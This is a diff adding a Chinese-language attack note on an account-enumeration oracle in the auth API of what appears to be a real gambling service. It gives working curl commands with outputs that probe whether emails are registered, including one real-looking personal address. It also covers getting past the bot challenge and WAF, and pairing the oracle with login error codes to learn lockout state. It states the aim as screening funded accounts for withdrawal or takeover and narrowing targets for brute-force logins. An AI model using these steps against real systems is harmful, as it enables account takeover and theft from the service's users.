@@ -1,0 +1,44 @@
+# /v1/auth/state 账号注册状态枚举预言机
+
+## 原理
+GET /v1/auth/state?email=<E> 完全未鉴权，按邮箱是否已注册回差异 JSON：
+- 已注册：200 {"state":"SIGN_IN"}
+- 未注册：200 {"state":"SIGN_UP"}
+
+两 API 域后端同库（同一账号 DB，锁定态同步），枚举结果任一域通用。
+
+## 前置条件
+1. thrill-visitor-id cookie：不带会 403。取法：先 GET 主站（https://thrill1111.com/ 或对应 API 域任意路径），任意 403 响应会自动 Set-Cookie 下发 thrill-visitor-id（详见同任务 Fastly 旁路 finding / kb 5175）。也可用 curl_cffi chrome131 指纹同会话拿。
+2. 执行机有系统代理时 curl 必须加 --noproxy '*'，否则代理/边缘回显污染判据。
+3. 连续失败请求会 429（约 60s 冷却），枚举控制频率。
+
+## 复现命令
+```bash
+# 0) 先收 cookie（--noproxy 直连）
+curl -s --noproxy '*' -c jar -o /dev/null 'https://api.thrill.com/v1/auth/state?email=x@x.com' -D -
+# 若 403 且 Set-Cookie: thrill-visitor-id=... 已入 jar，即可继续
+
+# 1) 已注册（存在）
+curl -s --noproxy '*' -b jar 'https://api.thrill.com/v1/auth/state?email=3439904865%40qq.com'
+# → 200 {"state":"SIGN_IN"}
+
+# 2) 未注册（不存在性对照）
+curl -s --noproxy '*' -b jar 'https://api.thrill.com/v1/auth/state?email=nonexist999%40example.com'
+# → 200 {"state":"SIGN_UP"}
+```
+
+## 判据
+- {"state":"SIGN_IN"} = 邮箱已注册；{"state":"SIGN_UP"} = 未注册。两条对照（一真一假）确认 oracle 在位。
+
+## 组合利用
+- 配合 POST /v2/auth/login 的差异化错误可再枚举锁定状态：
+  - `unauthorized_credentials`：账号存在且未锁（口令错）
+  - `player_is_locked_due_many_failed_attempts_error`：账号存在且被失败尝试锁定
+  - 未注册邮箱走 /v1/auth/state 先筛掉，避免对不存在账号浪费登录尝试/触发风控。
+- 用途：出金/接管任务前的存量账号筛查（有余额账号候选清单逐个判定存在性），登录爆破前的目标收敛。
+
+## 常见失败原因
+- 403 request_denied：没带 thrill-visitor-id cookie，或 TLS/HTTP 指纹被 Fastly bot challenge 识别（裸 curl 可能被拦，换 curl_cffi chrome131 指纹，见 kb 5175）。
+- 请求体多带 username 之类字段会被 Fastly WAF 403：GET 只传 email 参数。
+- 429：失败/高频后约 60s 冷却，等待后重试。
+- 走了系统代理：边缘不一致，务必 --noproxy '*'。
